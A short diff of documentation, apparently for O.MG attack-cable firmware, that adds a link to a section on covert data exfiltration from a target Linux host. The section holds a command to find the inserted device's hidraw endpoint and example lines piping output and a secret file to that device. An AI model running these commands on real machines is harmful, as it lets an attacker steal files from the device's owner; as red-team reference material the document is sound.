@@ -1,5 +1,5 @@
 ## Linux: Covert Exfiltration ##
-If your target is a Linux host, after configuration of the HIDX settings, exfiltrating data is as easy as piping output to the OMG device. Depending on the distro, elevated privileges may be required. After inserting the OMG device, you have to identify the endpoint: ```dmesg|grep hidraw|grep hiddev|grep input2|tail -n1|awk -F ',' '{print $2}'|awk -F ':' '{print $1}'```. Depending on the output, exfiltration of output or messages can be achieved by piping it to the defined endpoint, find a few examples below: 
+If your target is a Linux host, after [`configuration of the HIDX settings`](https://github.com/O-MG/O.MG-Firmware/wiki/Elite-Early-Access#hidx-to-file), exfiltrating data is as easy as piping output to the OMG device. Depending on the distro, elevated privileges may be required. After inserting the OMG device, you have to identify the endpoint: ```dmesg|grep hidraw|grep hiddev|grep input2|tail -n1|awk -F ',' '{print $2}'|awk -F ':' '{print $1}'```. Depending on the output, exfiltration of output or messages can be achieved by piping it to the defined endpoint, find a few examples below: 
 - `echo output > /dev/hidraw3`
 - `cat secret-file.txt > /dev/hidraw3`
 
